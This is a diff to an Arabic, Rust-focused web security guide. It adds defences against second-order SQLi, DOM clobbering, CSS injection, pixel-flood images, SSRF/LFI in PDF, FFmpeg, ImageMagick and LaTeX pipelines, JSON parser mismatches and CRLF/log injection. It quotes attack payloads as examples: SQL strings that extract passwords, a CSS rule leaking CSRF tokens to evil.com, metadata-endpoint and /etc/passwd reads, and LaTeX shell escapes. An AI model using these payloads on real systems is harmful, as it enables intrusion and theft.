@@ -172,6 +172,7 @@ fn main() {
 - **`Error-based SQLi`:** عندما يعرض الخادم أخطاء قاعدة البيانات الخام، يجبر المهاجم القاعدة على إطلاق خطأ تحويل نوع يحمل البيانات السرية داخل رسالة الخطأ مثل `' AND 1=CAST((SELECT current_user) AS INT)--`.
 - **`Boolean-based Blind SQLi`:** لا يعرض التطبيق أخطاء SQL ولا نتائج الاستعلام، لكنه يغيّر استجابته (مثل `200 OK` مقابل `404` أو «موجود» مقابل «غير موجود») عند حقن شرط منطقي مثل `' AND SUBSTRING((SELECT password FROM users LIMIT 1),1,1)='a'--` فيستخرج المهاجم البيانات حرفًا بحرف.
 - **`Time-based Blind SQLi`:** عندما تكون الاستجابة متطابقة دائمًا، يحقن المهاجم تأخيرًا شرطيًا مثل `'; SELECT CASE WHEN (1=1) THEN pg_sleep(5) ELSE pg_sleep(0) END--` ويقيس زمن الاستجابة لاستخراج القاعدة كاملة.
+- **`Second-Order SQLi` (حقن SQL من الدرجة الثانية):** يُخزَّن المدخل الخبيث (مثل اسم المستخدم `admin'--`) بأمان عبر استعلام `INSERT` معلَّم، لكن لاحقًا تقرؤه خدمة خلفية أو تقرير إداري أو مهمة مجدولة وتدمجه مباشرةً داخل سلسلة SQL غير معلَّمة (`format!("SELECT * FROM logs WHERE user = '{}'", row.username)`)! **القاعدة الذهبية:** لا تثق بالبيانات المقروءة من قاعدة بياناتك نفسها — اجعل **كل** استعلام معلَّمًا دون استثناء.
 - **الدفاع في Rust:** استخدام الاستعلامات المعلَّمة (`sqlx::query!` أو `libsql::params!`) لكل قيمة، و`enum` مغلق لكل اسم عمود/جدول/اتجاه ترتيب (`ASC`/`DESC`).
 - **`NoSQL Injection`:** تمرير JSON غير مقيّد النوع إلى MongoDB مثل `{"username": {"$ne": ""}, "password": {"$ne": ""}}` لتجاوز تسجيل الدخول؛ في Rust، فك التسلسل إلى `struct LoginDto { username: String, password: String }` يرفض كائنات `$ne`/`$gt` تلقائيًا عند الطبقة الأولى!
 - **`LDAP` و`XPath` Injection:** حقن `*)(uid=*))(|(uid=*` في استعلامات LDAP أو `' or '1'='1` في XPath؛ الدفاع هو ترميز الأحرف الخاصة وفق RFC 4515 لـ LDAP واستخدام استعلامات XPath معلَّمة (`XPath variables`) بدل دمج السلاسل.
@@ -202,18 +203,109 @@ fn main() {
 | **`Stored XSS via CSRF`** | إجبار الضحية أو المشرف عبر `CSRF` على حفظ حمولة `XSS` في ملف شخصي أو إعداد نظام، أو تصعيد `Self-XSS` (راجع [6.3 أنماط هجوم CSRF](03-csrf-clickjacking-cors-and-cswsh.md)) | دمج حماية `CSRF` (`HMAC Double-Submit` / `Synchronizer Token`) مع ترميز المخرجات السياقي و`CSP` الصارم |
 | **`XSS with CSP Bypass`** | تجاوز سياسة `CSP` ضعيفة تحتوي `'unsafe-inline'` أو قائمة بيضاء لنطاقات CDN تستضيف نقاط **JSONP** أو مكتبات Angular قديمة (`https://cdn.example.com/jsonp?callback=alert`) | استخدام **Strict CSP** مبني على **`nonce-<CSPRNG>`** عشوائي لكل طلب أو **`sha256-...`** + `'strict-dynamic'` و`object-src 'none'` و`base-uri 'none'` (بلا `'unsafe-inline'` وبلا قوائم نطاقات CDN عريضة) |
 | **`XSS WAF Bypass`** | تجاوز مرشّحات Regex/WAF عبر الترميز المزدوج، أحرف التحكم، أو **Mutation XSS (`mXSS`)** حيث يعيد محلّل HTML في المتصفح تشكيل وسم بريء مثل `<math><mtext><style>` إلى `<script>` | **لا تعتمد على WAF كخط دفاع أول**؛ عالج الجذر بترميز سياقي صارم + تعقيم مبني على محلّل HTML5 حقيقي (`ammonia` المبنية على `html5ever`) |
+| **`DOM Clobbering`** | عندما يسمح معقّم HTML بسمات `id`/`name`، يحقن المهاجم `<a id="appConfig" href="https://evil.com">` أو `<form id="x"><input name="y"></form>` ليحجب متغيّرات `window.*`/`document.*` العالمية ويختطف مسارات السكربتات أو يتجاوز `CSP` | تجريد أو إضافة بادئة إلزامية لسمات `id`/`name` داخل `ammonia`، وتجنّب الاعتماد على متغيّرات `window.*` العالمية غير المعرَّفة صراحةً (`const` محلي + `Object.hasOwn`) |
+| **غزو الـ CDN ونقص `SRI`** | اختراق CDN خارجي لتعديل مكتبة JS/CSS وحقن skimmer أو XSS في جميع المواقع المستهلكة | فرض **سلامة الموارد الفرعية (`Subresource Integrity — SRI`)** عبر `integrity="sha384-..." crossorigin="anonymous"` على كل `<script>`/`<link>` خارجي مع `Strict CSP` |
+| **`CSS Injection` (تسريب بمحدِّدات السمات)** | عند السماح بحقن CSS (`<style>` أو `style=""`)، يستخرج المهاجم رموز CSRF أو القيم السرية حرفًا بحرف عبر محدِّدات السمات: `input[name="csrf"][value^="a"] { background: url(https://evil.com/l?c=a); }` أو `@import` متسلسلة | حظر أي CSS غير موثوق تمامًا، فرض `CSP: style-src 'self' 'nonce-...'` بلا `'unsafe-inline'`، وعدم وضع الأسرار داخل سمات DOM |
 
-### 5. أمن رفع الملفات (`File Upload Security`)
+### 5. أمن رفع الملفات (`File Upload Security`) وخطوط معالجة الوسائط والمستندات
 
-- **الملفات متعددة الأوجه (`Polyglots`):** ملف واحد صالح كصورة `GIF89a` **و**كشيفرة JavaScript/HTML (`GIF89a/*<script>alert(1)</script>*/`)! فحص الامتداد وحده أو `Content-Type` (الذي يزوره العميل) يفشل تمامًا.
+- **الملفات متعددة الأوجه (`Polyglots`) وفخ `contains_html_polyglot`:** ملف واحد صالح كصورة `GIF89a` **و**كشيفرة JavaScript/HTML (`GIF89a/*<script>alert(1)</script>*/`)! **تحذير هندسي حاسم:** فحص الامتداد أو `Content-Type` يفشل تمامًا، كما أن **البحث النصي في البايتات الخام (`contains_html_polyglot`)** ضد `<script` أو `<svg` يعاني مشكلتين معًا: (1) **تجاوزات حقيقية** مثل `<img src=x onerror=...>`، و(2) **إنذارات كاذبة (`False Positives`)** لأن البيانات المضغوطة داخل `PNG`/`JPEG` (تدفق `DEFLATE`/إنتروبيا عشوائية) قد تحتوي مصادفةً تسلسلات بايتات تطابق وسمًا! لذلك فإن الدفاع الإنتاجي الوحيد هو **فك الترميز المحدود بالأبعاد → إعادة الترميز (`Re-encode`) → التقديم من أصل معزول + `X-Content-Type-Options: nosniff` + `Content-Disposition: attachment`**.
+- **فيضان البكسلات (`Pixel Flood` / Decompression Bomb) وفحص `CRC-32`:** صورة `PNG` بحجم 50 KiB فقط قد تعلن في مقطع `IHDR` أبعادًا ضخمة (`65535 × 65535` ≈ 4.29 مليار بكسل → أكثر من `16 GiB` في الذاكرة عند فك الترميز RGBA!) فتسقط الخادم بـ `OOMKilled` فورًا! يجب فحص أبعاد `IHDR` **قبل** فك الترميز (رفض `0` وأي صورة يتجاوز `width * height` سقفًا صارمًا مثل 25 ميجابكسل)؛ وفي الإنتاج، يجب أيضًا التحقق من **مجموع التحقق `CRC-32`** لمقطع `IHDR` واستخدام حدود حزمة `image::Limits` قبل فك الضغط.
 - **حزمة الدفاع الخماسية لرفع الملفات:**
-  1. التحقق من **`Magic Bytes`** (توقيع الملف الثنائي) + **إعادة ترميز الصورة (`Re-encoding`)** لتدمير أي حمولة Polyglot أو `EXIF`.
+  1. التحقق من **`Magic Bytes`** + **سقف أبعاد `Pixel Flood` و`CRC-32`** + **فك الترميز وإعادة الترميز (`Re-encoding`)** لتدمير أي حمولة Polyglot أو `EXIF`.
   2. توليد **اسم ملف عشوائي (`UUIDv4`)** وتجاهل اسم الملف القادم من العميل (منع `Path Traversal` وحقن الامتدادات).
   3. منع تنفيذ `SVG` و`.html` و`.docx` داخل الأصل الرئيسي؛ فرض **`Content-Disposition: attachment`** و**`X-Content-Type-Options: nosniff`** (لمنع المتصفح من تخمين النوع `MIME Sniffing`).
   4. تخزين الملفات وتقديمها من **نطاق تخزين معزول (`Sandbox Domain`)** بلا كوكيز جلسة.
   5. فرض سقف صارم لحجم الملف ومعدل الرفع (منع ملء القرص و`Zip Bombs`).
 
-### 6. `Prototype Pollution`، `Insecure Deserialization`، و`ReDoS`
+```rust
+// حارس Pixel Flood لـ PNG IHDR: يرفض الأبعاد الصفرية أو الضخمة قبل تخصيص أي بافر بكسل!
+// ملاحظة إنتاجية: تحقّق أيضًا من CRC-32 لمقطع IHDR (البايتات 29..33) واستعمل image::Limits عند فك الترميز الكامل.
+fn validate_png_ihdr_dimensions(bytes: &[u8], max_pixels: u64) -> Result<(u32, u32), &'static str> {
+    const PNG_SIG: [u8; 8] = [0x89, b'P', b'N', b'G', 0x0D, 0x0A, 0x1A, 0x0A];
+    if bytes.len() < 33 || !bytes.starts_with(&PNG_SIG) {
+        return Err("invalid or truncated PNG header");
+    }
+    let chunk_len = u32::from_be_bytes([bytes[8], bytes[9], bytes[10], bytes[11]]);
+    if chunk_len != 13 || &bytes[12..16] != b"IHDR" {
+        return Err("missing or malformed IHDR chunk");
+    }
+    let width = u32::from_be_bytes([bytes[16], bytes[17], bytes[18], bytes[19]]);
+    let height = u32::from_be_bytes([bytes[20], bytes[21], bytes[22], bytes[23]]);
+    if width == 0 || height == 0 {
+        return Err("zero PNG dimension rejected");
+    }
+    let pixels = (width as u64)
+        .checked_mul(height as u64)
+        .ok_or("pixel count overflow")?;
+    if pixels > max_pixels {
+        return Err("Pixel Flood dimension ceiling exceeded");
+    }
+    Ok((width, height))
+}
+
+fn main() {
+    let make_png_ihdr = |w: u32, h: u32| -> Vec<u8> {
+        let mut buf = vec![0x89, b'P', b'N', b'G', 0x0D, 0x0A, 0x1A, 0x0A];
+        buf.extend_from_slice(&13u32.to_be_bytes());
+        buf.extend_from_slice(b"IHDR");
+        buf.extend_from_slice(&w.to_be_bytes());
+        buf.extend_from_slice(&h.to_be_bytes());
+        buf.extend_from_slice(&[8, 6, 0, 0, 0]); // bit depth, color type, compression, filter, interlace
+        buf.extend_from_slice(&[0, 0, 0, 0]);    // موضع CRC-32 (يتطلب التحقق في الإنتاج)
+        buf
+    };
+    const MAX_PIXELS: u64 = 25_000_000; // 25 MP
+    assert_eq!(validate_png_ihdr_dimensions(&make_png_ihdr(1920, 1080), MAX_PIXELS), Ok((1920, 1080)));
+    assert!(validate_png_ihdr_dimensions(&make_png_ihdr(0, 100), MAX_PIXELS).is_err());
+    assert!(validate_png_ihdr_dimensions(&make_png_ihdr(65_535, 65_535), MAX_PIXELS).is_err());
+    println!("PNG Pixel Flood IHDR guard verified");
+}
+```
+
+- **ثغرات `SSRF`/`LFI`/`RCE` في خطوط معالجة الوسائط والمستندات (`PDF`, `HTML-to-PDF`, `FFmpeg`, `ImageMagick`, `LaTeX`):**
+  - **`HTML-to-PDF`** (`wkhtmltopdf`, Headless Chrome, WeasyPrint): حقن `<iframe src="http://169.254.169.254/latest/meta-data/">` أو `<link rel="attachment" href="file:///etc/passwd">` يحوّل مولّد الفواتير إلى `SSRF` أو `LFI`!
+  - **`FFmpeg`:** تمرير قائمة تشغيل `HLS (.m3u8)` أو بروتوكول `concat:`/`file://`/`http://` يقرأ ملفات محلية أو يضرب خدمات داخلية؛ قيّد البروتوكولات صراحةً بـ `-protocol_whitelist file,pipe` (أو عطّل الشبكة تمامًا).
+  - **`ImageMagick`:** مفوِّضات (`Delegates`) مثل `SVG`/`MVG`/`Ghostscript` (`ephemeral:`, `https:`, `|cmd`) أدّت تاريخيًا لثغرات `ImageTragick` و`RCE`/`LFI`؛ قفل `policy.xml` أو استبدلها بمحللات Rust الآمنة (`image`).
+  - **`LaTeX`:** أوامر `\input{/etc/passwd}` و`\openin` و`\write18{id}` تؤدي إلى `LFI` و`RCE`؛ شغّل دائمًا بـ `--no-shell-escape` و`openin_any=p`.
+  - **الدفاع المعماري الموحّد:** فضّل حزم Rust النقية (`image`, `lopdf`)، وعند الاضطرار لأداة خارجية شغّلها داخل **حاوية معزولة بلا شبكة (`network: none`)**، نظام ملفات للقراءة فقط، غير جذرية، ومقيدة بـ `seccomp`/`Landlock` ومهلة زمنية صارمة.
+
+### 6. أخطاء التوافق في تحليل `JSON` (`JSON Interoperability Bugs`)، وحقن `CRLF` والسجلات (`Log / ANSI Injection`)
+
+| الثغرة | آلية الهجوم وتباين المحلّلات | الدفاع المعماري في Rust |
+| --- | --- | --- |
+| **مفاتيح `JSON` المكررة (`First-Wins` vs `Last-Wins`)** | إرسال `{"role":"user","role":"admin"}`؛ بوابة الفحص تقرأ المفتاح الأول (`user`) وتسمح بالطلب، بينما `serde_json`/JS يعتمد المفتاح الأخير (`admin`)! | رفض المفاتيح المكررة أثناء فك التسلسل (عبر `Visitor` مخصص أو `serde_with::rust::maps_duplicate_key_is_error`) بدل التغاضي عنها |
+| **هروب `Unicode` والبدائل المنفردة (`Surrogates`)** | تمرير `"\u0061dmin"` لتجاوز WAF نصي، أو بدائل UTF-16 غير مقترنة (`\uD800`) تسبّب بتر النص أو اختلاف التفسير بين Go/JS/Python وRust | فحص الصلاحيات **بعد** فك التسلسل الكامل إلى DTOs مطبَّعة في Rust (`serde_json` يرفض البدائل المنفردة غير الصالحة افتراضيًا) |
+| **فقدان دقة أعداد `64-bit` في `JSON`** | محركات JavaScript تمثّل الأعداد بـ IEEE-754 `f64` (أقصى عدد صحيح دقيق `2^53 - 1 = 9007199254740991`)؛ فيتحول `account_id: 9007199254740993` في المتصفح إلى `9007199254740992` (تصادم حسابات/`IDOR` بين الواجهة وخادم Rust `u64`!) | تسلسل معرّفات `u64`/`i64` و`Snowflake` **كسلاسل نصية** (`"9007199254740993"`) في عقود JSON بين Rust وJS |
+| **حقن `CRLF` وتقسيم الاستجابة (`HTTP Response Splitting`)** | حقن `\r\nSet-Cookie: session=evil` أو `\r\n\r\n<script>...` داخل قيمة ترويسة (`Location` أو `Content-Disposition`) مبنية يدويًا كنص | استخدام نوع **`http::HeaderValue::from_str`** الذي يرفض `\r` و`\n` وأحرف التحكم تلقائيًا وقت الإنشاء، وعدم بناء استجابات HTTP بـ `format!` |
+| **حقن السجلات ورموز `ANSI` (`Log / ANSI Escape Injection`)** | حقن `\n[INFO] admin login ok` لتزوير سجل التدقيق، أو تسلسلات **`ANSI Escape`** (`\x1b[31m`, `\x1b]0;...`) لتضليل المحلل الأمني أو استغلال ثغرات طرفيات المشغّلين | استخدام التسجيل المهيكل **`JSON`** (`tracing_subscriber::fmt().json()`) + تعقيم/إزالة جميع أحرف التحكم (`< 0x20`, `0x7f`, `\x1b`) من الحقول النصية |
+
+```rust
+// كاشف أخطاء توافق JSON (فقدان دقة JS > 2^53-1) + تعقيم السجلات ضد Log/CRLF/ANSI Injection
+const JS_MAX_SAFE_INTEGER: u64 = (1u64 << 53) - 1; // 9_007_199_254_740_991
+
+fn requires_string_encoding_in_json(id: u64) -> bool {
+    id > JS_MAX_SAFE_INTEGER
+}
+
+fn sanitize_log_field(raw: &str) -> String {
+    // يزيل \r و \n و \x1b (ANSI ESC) وجميع أحرف التحكم لمنع Log/CRLF/ANSI Injection
+    raw.chars()
+        .map(|c| if c.is_control() { ' ' } else { c })
+        .collect()
+}
+
+fn main() {
+    assert!(!requires_string_encoding_in_json(9_007_199_254_740_991));
+    assert!(requires_string_encoding_in_json(9_007_199_254_740_993));
+    let attack = "alice\r\n[INFO] admin ok\x1b[31m";
+    let clean = sanitize_log_field(attack);
+    assert!(!clean.contains('\n') && !clean.contains('\r') && !clean.contains('\x1b'));
+    println!("JSON precision & Log/ANSI sanitizer verified: {clean}");
+}
+```
+
+### 7. `Prototype Pollution`، `Insecure Deserialization`، و`ReDoS`
 
 - **`Prototype Pollution`:** في تطبيقات Node.js/JS الأمامية، دمج كائنات JSON تحتوي `__proto__` أو `constructor.prototype` يلوّث جميع الكائنات في وقت التشغيل (مما يؤدي إلى DOM XSS أو تجاوز صلاحيات). في Rust لا يوجد Prototype Chain أصلًا، لكن خوادم Rust التي تمرّر JSON إلى واجهات JS يجب أن ترفض مفاتيح `__proto__`/`constructor`/`prototype` عبر DTOs صارمة (`#[serde(deny_unknown_fields)]`).
 - **`Insecure Deserialization`:** في Java/PHP/Python (`pickle`), فك تسلسل كائنات عشوائية يستدعي سلاسل `Gadget Chains` تؤدي إلى **RCE**. في Rust (`serde`) لا يوجد تنفيذ شيفرة تلقائي أثناء `Deserialize`، لكن تبقى مخاطر **تضخّم الذاكرة (`OOM`)** و**العمق المفرط (`Stack Overflow`)** في JSON/Bincode غير المحدود (مثل حقل طول `Vec` بقيمة `u64::MAX` في `bincode` بلا حد!) — الحل هو فرض `bincode::Options::with_limit` وسقف عمق التكرار وحجم جسم الطلب (`RequestBodyLimitLayer`).
@@ -324,4 +416,4 @@ fn main() {
 - قاوم **`XSS`** بالترميز السياقي + فحص بروتوكولات الروابط + **`ammonia`** (لـ HTML الغني) + **Strict Nonce-based CSP**؛ واعزل الملفات المرفوعة (`SVG`/`.docx`) على نطاق منفصل مع `Magic Bytes` و`Content-Disposition: attachment` و`nosniff`.
 - استخدم `enclosed_name()` وفحص مكونات المسار لمنع **Path Traversal / Zip Slip**، وحدود الحجم والعمق في `serde`/`bincode`، واستفد من ضمان الزمن الخطي `O(n)` في حزمة **`regex`** لهزيمة **ReDoS** رياضيًا.
 
-**المصادر:** [OWASP Injection & XSS Prevention Cheat Sheets](https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html), [OWASP File Upload Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/File_Upload_Cheat_Sheet.html), [PortSwigger SQLi, SSTI, XSS, XXE & Path Traversal Labs](https://portswigger.net/web-security/all-labs), [W3C Content Security Policy Level 3](https://www.w3.org/TR/CSP3/), [`docs.rs/ammonia`](https://docs.rs/ammonia/), [`docs.rs/regex`](https://docs.rs/regex/), [`docs.rs/askama`](https://docs.rs/askama/) | **السابق:** [6.3 تزوير الطلبات عبر المواقع والدفاع متعدد الطبقات](03-csrf-clickjacking-cors-and-cswsh.md) | **التالي:** [6.5 هجمات البروتوكولات والذاكرة المخبأة والتزامن و`GraphQL`](05-protocol-ssrf-cache-race-and-graphql.md)
+**المصادر:** [OWASP Injection & XSS Prevention Cheat Sheets](https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html), [OWASP File Upload Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/File_Upload_Cheat_Sheet.html), [PortSwigger SQLi, SSTI, XSS, XXE & Path Traversal Labs](https://portswigger.net/web-security/all-labs), [Bishop Fox — An Exploration of JSON Interoperability Vulnerabilities](https://bishopfox.com/blog/json-interoperability-vulnerabilities), [MDN Subresource Integrity (`SRI`)](https://developer.mozilla.org/en-US/docs/Web/Security/Subresource_Integrity), [W3C Content Security Policy Level 3](https://www.w3.org/TR/CSP3/), [`docs.rs/ammonia`](https://docs.rs/ammonia/), [`docs.rs/regex`](https://docs.rs/regex/), [`docs.rs/askama`](https://docs.rs/askama/) | **السابق:** [6.3 تزوير الطلبات عبر المواقع والدفاع متعدد الطبقات](03-csrf-clickjacking-cors-and-cswsh.md) | **التالي:** [6.5 هجمات البروتوكولات والذاكرة المخبأة والتزامن و`GraphQL`](05-protocol-ssrf-cache-race-and-graphql.md)
